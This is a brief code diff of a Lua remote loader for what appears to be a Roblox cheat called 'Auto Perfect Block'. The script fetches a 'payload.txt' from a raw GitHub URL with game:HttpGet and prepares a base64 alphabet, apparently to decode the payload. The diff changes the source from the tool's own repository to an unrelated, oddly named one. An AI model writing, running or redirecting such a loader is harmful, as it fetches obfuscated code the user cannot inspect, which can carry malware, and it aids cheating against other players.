@@ -1,5 +1,5 @@
 -- Auto Perfect Block remote loader
-local u = "https://raw.githubusercontent.com/zhhd6/auto-perfect-block/main/payload.txt"
+local u = "https://raw.githubusercontent.com/zhhd6/Axxgch/main/payload.txt"
 local d = game:HttpGet(u)
 local a = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
 local m = {}
